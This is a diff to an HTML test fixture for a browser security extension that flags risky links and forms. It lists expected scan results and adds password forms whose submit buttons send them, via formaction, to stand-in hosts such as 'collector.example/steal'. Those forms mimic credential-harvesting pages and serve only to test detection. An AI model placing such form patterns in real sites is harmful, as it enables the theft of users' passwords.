@@ -34,15 +34,15 @@ the explicit-port heuristic's count changes.</p>
 
 <div class="expect">
   <strong>Expected popup:</strong> Current Page reads <strong>localhost:8000</strong> (it said "Not scanned yet" before the scan).
-  Status line ends "<strong>31 links, 3 buttons, 6 forms, 1 iframe. Risk score: 100/100.</strong>" (raw total 180, capped).
+  Status line ends "<strong>31 links, 7 buttons, 11 forms, 1 iframe. Risk score: 100/100.</strong>" (raw total 180, capped).
   Exactly <strong>6 findings</strong>:
   <ol>
     <li><strong>Potentially suspicious URL structure</strong> — HIGH — "Matched 9 elements on this page." — 8 reason bullets</li>
     <li><strong>Link text does not match its destination</strong> — MEDIUM — "Matched 3 elements on this page." — 3 reason bullets</li>
     <li><strong>Link appears download-related</strong> — HIGH — "Matched 5 elements on this page." — 7 reason bullets</li>
     <li><strong>New tab can reach back to this page</strong> — LOW — "Matched 1 element on this page." — 1 bullet naming <code>partner.example</code></li>
-    <li><strong>Form submits without encryption</strong> — HIGH — "Matched 2 elements on this page." — 3 bullets (two hosts, plus "contains a password field")</li>
-    <li><strong>Password form submits to another host</strong> — MEDIUM — "Matched 2 elements on this page." — 2 bullets naming <code>login.example</code> and <code>accounts.example</code></li>
+    <li><strong>Form submits without encryption</strong> — HIGH — "Matched 3 elements on this page." — 4 bullets, the last "A submit button on the form sends it to collector.example…"</li>
+    <li><strong>Password form submits to another host</strong> — MEDIUM — "Matched 5 elements on this page." — 5 bullets: <code>login.example</code>, <code>accounts.example</code>, then three "one of its submit buttons" bullets naming <code>collector.example</code>, <code>images.example</code> and <code>detached.example</code></li>
   </ol>
   Each <em>type</em> counts once however many elements match it.
 </div>
@@ -99,9 +99,10 @@ from <code>localhost:8000</code>, they trip the port heuristic.</p>
 </table>
 
 <h2>Group 5 — forms (two finding types)</h2>
-<p class="note">Nothing is ever submitted: the fields are empty and there
-are no submit buttons. The extension reads where each form <em>would</em>
-submit, never what is typed into it.</p>
+<p class="note">Nothing is ever submitted: a script at the bottom of this
+page cancels every form submission, the fields are empty, and every
+destination uses the reserved <code>.example</code> domain. The extension
+reads where each form <em>would</em> submit, never what is typed into it.</p>
 
 <p>Login form posting over plain http to another host — trips <strong>both</strong>
 form rules (unencrypted: HIGH because of the password field; other host: MEDIUM):</p>
@@ -123,12 +124,43 @@ read the hidden field instead of the form's real action and saw nothing:</p>
   <label>Password <input type="PASSWORD" name="pwd"></label>
 </form>
 
-<p class="note">Control forms — neither should produce a finding:</p>
+<p>Password form whose own action points back at this page, with a submit button
+whose <code>formaction</code> sends it elsewhere over http — trips <strong>both</strong>
+form rules, through the button:</p>
+<form action="/login" method="post">
+  <label>Password <input type="password" name="pass"></label>
+  <button formaction="http://collector.example/steal">Sign in</button>
+</form>
+
+<p>Password form whose <em>image</em> submit button sends it to another host — other
+host, through the button. Image inputs aren't in a form's <code>elements</code>,
+so the scanner has to find them separately:</p>
+<form action="/login" method="post">
+  <label>Password <input type="password" name="pass"></label>
+  <input type="image" src="sign-in.png" alt="Sign in (image button)" formaction="https://images.example/signin">
+</form>
+
+<p>Password form whose submit button sits outside it, linked by
+<code>form="detached-login"</code> — other host, through the button:</p>
+<form id="detached-login" action="/login" method="post">
+  <label>Password <input type="password" name="pass"></label>
+</form>
+<button form="detached-login" formaction="https://detached.example/signin">Sign in (detached button)</button>
+
+<p class="note">Control forms — none should produce a finding:</p>
 <form data-control action="/login" method="post">
   <label>Password (posts to this page's own localhost origin) <input type="password" name="p"></label>
 </form>
 <form data-control method="dialog">
   <label>Password (dialog form: submits nothing) <input type="password" name="p"></label>
+</form>
+<form data-control action="/login" method="post">
+  <label>Password (its button uses formmethod="dialog", which sends nothing) <input type="password" name="p"></label>
+  <button formmethod="dialog" formaction="http://collector.example/x">Close</button>
+</form>
+<form data-control action="/login" method="post">
+  <label>Password (its button is type="button", not a submit button) <input type="password" name="p"></label>
+  <button type="button" formaction="https://collector.example/">Script-only button</button>
 </form>
 
 <h2>Controls — none of these should produce a finding</h2>
@@ -160,5 +192,10 @@ read the hidden field instead of the form's real action and saw nothing:</p>
 </form>
 <iframe title="inert frame" srcdoc="<p>inert</p>" width="200" height="60"></iframe>
 
+<script>
+  // Cancels every form submission on this page, so pressing a button by
+  // accident sends nothing. The scanner never runs this; it reads markup.
+  document.addEventListener("submit", (event) => event.preventDefault(), true);
+</script>
 </body>
 </html>
